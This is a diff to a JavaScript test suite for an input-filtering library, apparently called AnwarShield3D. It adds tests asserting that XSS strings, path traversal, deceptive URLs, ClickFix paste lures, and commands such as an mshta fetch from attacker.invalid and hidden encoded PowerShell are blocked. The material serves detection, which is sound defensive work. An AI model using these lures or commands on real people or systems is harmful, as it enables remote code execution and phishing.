@@ -20,13 +20,13 @@ const semanticFamilies = sandbox.__ANWAR_SEMANTIC_TEST_FIXTURES__;
 assert.ok(Array.isArray(semanticFamilies), 'Semantic phrase fixtures must be available only in this isolated test sandbox.');
 const shield=sandbox.AnwarShield3D;
 
-test('version',()=>assert.equal(shield.version,'0.10.0'));
+test('version',()=>assert.equal(shield.version,'0.11.0'));
 
 test('upgrades a previously loaded 0.9.0 shield instance',()=>{
  const legacySandbox={...sandbox,AnwarShield3D:{version:'0.9.0'}};
  legacySandbox.globalThis=legacySandbox;
  vm.runInNewContext(source,legacySandbox,{filename:'anwar-shield-3d.js'});
- assert.equal(legacySandbox.AnwarShield3D.version,'0.10.0');
+ assert.equal(legacySandbox.AnwarShield3D.version,'0.11.0');
 });
 test('blocks isolated attack vocabulary',()=>{
  for(const value of ['XSS','xss','SQL Injection','RCE','CSRF','SSRF','XXE','SSTI','LFI','RFI','Path Traversal','Prototype Pollution','Phishing','Reverse Shell','LDAP Injection','NoSQL Injection','Command Injection']){
@@ -53,6 +53,33 @@ test('blocks common XSS and malicious URLs',()=>{
  for(const value of ['<script>alert(1)</script>','<img src=x onerror=alert(1)>','javascript:alert(1)','<svg onload=alert(1)>','https://example.test/?q=%3Cscript%3Ealert(1)%3C%2Fscript%3E','https://example.test/%2e%2e/%2e%2e/etc/passwd']){
   assert.equal(shield.inspect(value).status,'blocked',value);
  }
+});
+test('blocks deceptive URL authorities, redirect chains, reserved hosts, IDN and test-net addresses',()=>{
+ for(const value of [
+  'https://evil.example/login?redirect=https://example.com',
+  'https://example.com@evil.example/',
+  'https://example.com.evil.example/',
+  'https://example.invalid/verify-account',
+  'https://google.com@192.0.2.1/https://xn--e1afmkfd.xn--p1ai/'
+ ]){
+  assert.equal(shield.inspect(value).status,'blocked',value);
+ }
+});
+test('blocks ClickFix and FileFix paste lures plus hidden Unicode tag smuggling',()=>{
+ for(const value of [
+  'To verify you are human, copy this command into PowerShell and press Enter.',
+  'Press Win+R, paste the following command, and press Enter.',
+  'File Explorer address bar: paste this command to verify your files.',
+  'powershell -NoProfile -WindowStyle Hidden -EncodedCommand SGVsbG8=',
+  'mshta.exe https://attacker.invalid/payload',
+  'تحقق من أنك إنسان، انسخ هذا الأمر التالي إلى باورشيل ثم الصقه.',
+  'osascript -e do shell script'
+ ]){
+  assert.equal(shield.inspect(value).status,'blocked',value);
+ }
+ const tag=String.fromCodePoint(0xE006D);
+ assert.equal(shield.inspect('https://exa'+tag+'mple.com').status,'blocked');
+ assert.equal(shield.inspect('https://example.com/article').status,'clean');
 });
 test('blocks encoded and obfuscated XSS and traversal variants',()=>{
  for(const value of ['%3Cscript%3Ealert(1)%3C/script%3E','%253Cscript%253Ealert(1)%253C/script%253E','&#x3c;script&#x3e;alert(1)','\\x3cscript\\x3ealert(1)','%252e%252e%252fsecret.txt']){
@@ -289,7 +316,7 @@ test('contenteditable: rejects malicious paste and drag-drop before insertion',(
  handlers.focusin({target:editor});
  const paste={
   target:editor,defaultPrevented:false,stopped:false,
-  clipboardData:{getData(type){return type==='text/plain'?'<script>alert(1)</script>':'';}},
+  clipboardData:{getData(type){return type==='text/plain'?'To verify you are human, copy this command into PowerShell and press Enter.':'';}},
   preventDefault(){this.defaultPrevented=true;},
   stopImmediatePropagation(){this.stopped=true;}
  };
